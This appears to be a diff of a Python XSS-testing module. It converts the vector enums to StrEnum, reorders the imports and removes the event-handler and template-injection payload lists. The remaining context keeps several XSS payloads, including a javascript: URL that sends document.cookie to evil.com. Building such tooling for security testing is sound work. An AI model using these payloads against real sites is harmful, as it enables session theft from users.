@@ -2,15 +2,13 @@
 
 from __future__ import annotations
 
-from dataclasses import dataclass
-from typing import Any
-from enum import Enum
 import re
-import json
-import urllib.parse
+from dataclasses import dataclass
+from enum import StrEnum
+from typing import Any
 
 
-class DOMXSSVector(str, Enum):
+class DOMXSSVector(StrEnum):
     """Types of DOM-based XSS vectors."""
     LOCATION_HREF = "location_href"
     LOCATION_HASH = "location_hash"
@@ -41,7 +39,7 @@ class DOMXSSVector(str, Enum):
     TEMPLATE = "template"
 
 
-class PostMessageVector(str, Enum):
+class PostMessageVector(StrEnum):
     """Types of postMessage attack vectors."""
     ORIGIN_VALIDATION = "origin_validation"
     MESSAGE_TAMPERING = "message_tampering"
@@ -160,25 +158,6 @@ def generate_dom_xss_payloads() -> list[DOMXSSPayload]:
         'javascript:fetch("https://evil.com?c="+document.cookie)',
         'data:text/html,<script>alert(1)</script>',
         'vbscript:msgbox(1)',
-    ]
-
-    # Event handler payloads
-    event_payloads = [
-        'onload=alert(1)',
-        'onerror=alert(1)',
-        'onmouseover=alert(1)',
-        'onfocus=alert(1)',
-        'onanimationstart=alert(1)',
-        'ontransitionend=alert(1)',
-    ]
-
-    # Template literal payloads
-    template_payloads = [
-        '${alert(1)}',
-        '#{alert(1)}',
-        '{{alert(1)}}',
-        '<%= alert(1) %>',
-        '<% alert(1) %>',
     ]
 
     # Generate payloads for each sink
